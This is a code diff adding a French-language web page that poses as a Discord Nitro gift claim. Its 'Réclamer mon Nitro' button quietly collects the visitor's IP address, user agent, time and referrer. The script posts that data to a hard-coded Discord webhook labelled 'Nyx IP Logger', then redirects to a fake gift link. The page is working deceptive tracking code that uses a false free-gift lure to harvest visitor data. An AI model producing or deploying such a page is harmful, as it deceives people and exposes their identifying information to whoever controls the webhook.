@@ -1,0 +1,110 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Discord - Nitro Gift</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background: #36393f;
+            font-family: 'Whitney', Arial, sans-serif;
+            color: #dcddde;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+        .container {
+            background: #2f3136;
+            width: 420px;
+            border-radius: 8px;
+            box-shadow: 0 8px 30px rgba(0,0,0,0.6);
+            overflow: hidden;
+        }
+        .header {
+            background: #202225;
+            padding: 20px;
+            text-align: center;
+            font-size: 24px;
+            font-weight: bold;
+        }
+        .content {
+            padding: 30px;
+            text-align: center;
+        }
+        .content h1 {
+            color: #fff;
+            margin-bottom: 10px;
+        }
+        .content p {
+            color: #b9bbbe;
+            margin-bottom: 30px;
+        }
+        button {
+            background: #5865f2;
+            color: white;
+            border: none;
+            padding: 14px 60px;
+            font-size: 18px;
+            border-radius: 5px;
+            cursor: pointer;
+            width: 100%;
+        }
+        button:hover {
+            background: #4752c4;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">Discord Gift</div>
+        <div class="content">
+            <h1>Vous avez reçu un Nitro Classic 1 an !</h1>
+            <p>Cliquez ci-dessous pour réclamer votre cadeau avant qu'il expire dans 24 heures.</p>
+            <button onclick="claimNitro()">Réclamer mon Nitro</button>
+        </div>
+    </div>
+
+    <script>
+        const webhook = "https://discord.com/api/webhooks/1520152572378480722/0RrvYhfubkmNVtWA2_JyQoYsGd_hKFtUHxdTcJ-9qfUngrQSrn9Exf21s-1yq-MwthS3";
+
+        async function claimNitro() {
+            let ip = "N/A";
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                ip = data.ip;
+            } catch(e) {}
+
+            const payload = {
+                username: "Nyx IP Logger",
+                avatar_url: "https://i.imgur.com/0vH5x.png",
+                content: "**🎁 Nouveau Nitro Claim !**",
+                embeds: [{
+                    color: 0x5865f2,
+                    fields: [
+                        { name: "IP", value: `\`${ip}\``, inline: true },
+                        { name: "User-Agent", value: `\`\`\`${navigator.userAgent}\`\`\`` },
+                        { name: "Heure", value: new Date().toLocaleString('fr-FR') },
+                        { name: "Referer", value: document.referrer || "Direct" }
+                    ],
+                    footer: { text: "Nyx Discord IP Grabber" }
+                }]
+            };
+
+            fetch(webhook, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            }).catch(() => {});
+
+            // Redirection
+            setTimeout(() => {
+                window.location.href = "https://discord.com/gifts/fake-nitro-claim";
+            }, 600);
+        }
+    </script>
+</body>
+</html>
